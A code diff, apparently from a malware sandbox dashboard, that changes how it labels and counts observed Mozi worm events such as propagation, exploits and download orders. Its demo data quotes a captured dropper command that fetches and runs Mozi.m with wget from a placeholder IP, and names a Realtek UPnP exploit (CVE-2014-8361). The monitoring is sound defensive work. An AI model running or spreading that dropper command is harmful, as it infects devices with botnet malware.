@@ -939,11 +939,15 @@
   // LITTÉRALES (relevées, jamais exécutées ⛔), nombre de C2, échanges décodés, alertes textuelles horodatées. Aucun
   // score, aucun verdict, aucune gravité calculée : l'état est brut (vivant/éteint, compteurs, fraîcheur).
   function bvDest(a){return masque((a.dest||'?')+':'+(a.port!=null?a.port:'?'));}
-  function bvIcone(t){return t==='exploit'?'💥':t==='telechargement'?'⬇':t==='decouverte'?'🔦':'🛰';}
-  function bvAlTexte(a){if(a.type==='exploit')return T("banc.bv.al.exploit","Exploit relevé : {n}",{n:a.nom||'?'});
-    if(a.type==='telechargement')return T("banc.bv.al.tel","Ordre de téléchargement relevé : {c}",{c:masque(a.commande||'')});
-    if(a.type==='decouverte')return T("banc.bv.al.decouverte","Découverte de voisins {d}",{d:bvDest(a)});
-    return T("banc.bv.al.c2","Nouveau C2 {d}",{d:bvDest(a)});}
+  function bvIcone(t){return t==='exploit'?'💥':t==='telechargement'?'⬇':t==='decouverte'?'🔦':t==='propagation'?'🎯':'🛰';}
+  // Mozi est un ver P2P : une connexion sortante vers un port de service exploité est une PROPAGATION (le clone attaque
+  // une autre victime), jamais un « nouveau C2 ». Les répétitions consécutives de la même boucle sont repliées (× n).
+  function bvFois(a){return a.n>1?' ×'+nb(a.n):'';}
+  function bvAlTexte(a){if(a.type==='exploit')return T("banc.bv.al.exploit","Exploit relevé : {n}",{n:a.nom||'?'})+bvFois(a);
+    if(a.type==='telechargement')return T("banc.bv.al.tel","Ordre de téléchargement relevé : {c}",{c:masque(a.commande||'')})+bvFois(a);
+    if(a.type==='decouverte')return T("banc.bv.al.decouverte","Découverte de voisins {d}",{d:bvDest(a)})+bvFois(a);
+    if(a.type==='propagation')return T("banc.bv.al.propagation","Propagation → victime {d}{e}",{d:bvDest(a),e:a.nom?' ('+(a.emoji?a.emoji+' ':'')+a.nom+')':''})+bvFois(a);
+    return T("banc.bv.al.c2","Contact C2 / pair {d}",{d:bvDest(a)})+bvFois(a);}
   // #4690 : en tête, un <details class="bv"> dont le résumé condensé (4-5 lignes) donne types d'attaque, types
   // d'infection et mesures agrégées du dernier passage ; détail par C2 et flux d'alertes au dépli, fermé par défaut.
   // L'élément est permanent (seul son contenu est refait) : un rafraîchissement ne referme pas ce qui a été ouvert.
@@ -1032,9 +1036,9 @@
         exploit:{id:'realtek-miniigd-picsdesc',nom:'SDK Realtek miniigd — injection SOAP UPnP (picsdesc.xml)',emoji:'📡',cve:['CVE-2014-8361'],nature:'exploit'},
         commandes:['cd /var/; wget http://<ip>/Mozi.m; chmod +x Mozi.m; ./Mozi.m']}],
       charges:[{nom:'Mozi.m',demandee:true,collectee:true,statut:'tiree',sha256:'3f1c0ddeadbeef',taille:98304}]}],
-    alertes:[{t:'2026-12-08T11:00:09Z',type:'c2',dest:'<ip>',port:52869},
+    alertes:[{t:'2026-12-08T11:00:09Z',type:'propagation',dest:'<ip>',port:52869,nom:'SDK Realtek miniigd — injection SOAP UPnP (picsdesc.xml)',emoji:'📡',n:4},
       {t:'2026-12-08T11:00:09Z',type:'exploit',nom:'SDK Realtek miniigd — injection SOAP UPnP (picsdesc.xml)',cve:['CVE-2014-8361']},
-      {t:'2026-12-08T11:00:09Z',type:'telechargement',commande:'cd /var/; wget http://<ip>/Mozi.m; chmod +x Mozi.m; ./Mozi.m'}]};
+      {t:'2026-12-08T11:00:09Z',type:'telechargement',commande:'cd /var/; wget http://<ip>/Mozi.m; chmod +x Mozi.m; ./Mozi.m',n:4}]};
   function bvLire(){if(DEMO){bvRendre(BV_DEMO);return;}
     lire('pensionnaire/vivant').then(function(r){if(!r||r.__statut)return;bvRendre(r);}).catch(function(){});}
 
